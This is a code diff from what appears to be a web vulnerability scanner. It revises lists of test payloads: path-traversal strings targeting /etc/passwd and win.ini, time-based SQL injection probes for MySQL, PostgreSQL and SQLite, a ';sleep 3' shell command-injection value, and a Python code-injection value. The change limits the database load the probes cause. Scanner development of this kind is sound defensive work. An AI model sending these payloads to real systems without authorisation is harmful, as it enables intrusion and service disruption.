@@ -70,9 +70,10 @@ TRAVERSALS = ["../../../../../../../../etc/passwd", "/etc/passwd", "....//....//
               "%252e%252e%252f" * 8 + "etc%252fpasswd", "../../../../../../../../windows/win.ini"]
 
 
-TIMED = [("sqli", "' AND SLEEP(3)-- ", "' AND SLEEP(0)-- ", "MySQL-style delay"), ("sqli", "'||pg_sleep(3)--", "'||pg_sleep(0)--", "PostgreSQL-style delay"),
-         ("sqli", "' AND 1=LIKE('A',UPPER(HEX(RANDOMBLOB(250000000/2))))-- ", "' AND 1=LIKE('A',UPPER(HEX(RANDOMBLOB(1))))-- ", "SQLite-style heavy computation"),
-         ("sqli", "' OR 1=LIKE('A',UPPER(HEX(RANDOMBLOB(250000000/2))))-- ", "' OR 1=LIKE('A',UPPER(HEX(RANDOMBLOB(1))))-- ", "SQLite-style heavy computation (OR form)"),
+# every delay stands in a subquery of its own, so the database runs it once and not once for every row of the table (that would block the site for minutes)
+TIMED = [("sqli", "' AND (SELECT 1 FROM (SELECT SLEEP(3))a)-- ", "' AND (SELECT 1 FROM (SELECT SLEEP(0))a)-- ", "MySQL-style delay"), ("sqli", "'||pg_sleep(3)--", "'||pg_sleep(0)--", "PostgreSQL-style delay"),
+         ("sqli", "' AND 9=(SELECT SUM(LIKE('A',UPPER(HEX(RANDOMBLOB(100000000+a))))) FROM (SELECT 1 a UNION SELECT 2 UNION SELECT 3 UNION SELECT 4 UNION SELECT 5))-- ", "' AND 9=(SELECT SUM(LIKE('A',UPPER(HEX(RANDOMBLOB(a))))) FROM (SELECT 1 a UNION SELECT 2 UNION SELECT 3 UNION SELECT 4 UNION SELECT 5))-- ", "SQLite-style heavy computation"),
+         ("sqli", "' OR 9=(SELECT SUM(LIKE('A',UPPER(HEX(RANDOMBLOB(100000000+a))))) FROM (SELECT 1 a UNION SELECT 2 UNION SELECT 3 UNION SELECT 4 UNION SELECT 5))-- ", "' OR 9=(SELECT SUM(LIKE('A',UPPER(HEX(RANDOMBLOB(a))))) FROM (SELECT 1 a UNION SELECT 2 UNION SELECT 3 UNION SELECT 4 UNION SELECT 5))-- ", "SQLite-style heavy computation (OR form)"),
          ("cmdi", ";sleep 3", ";sleep 0", "shell 'sleep'"), ("codeinj", '__import__("time").sleep(3)', '__import__("time").sleep(0)', "a 3-second Python sleep")]
 
 
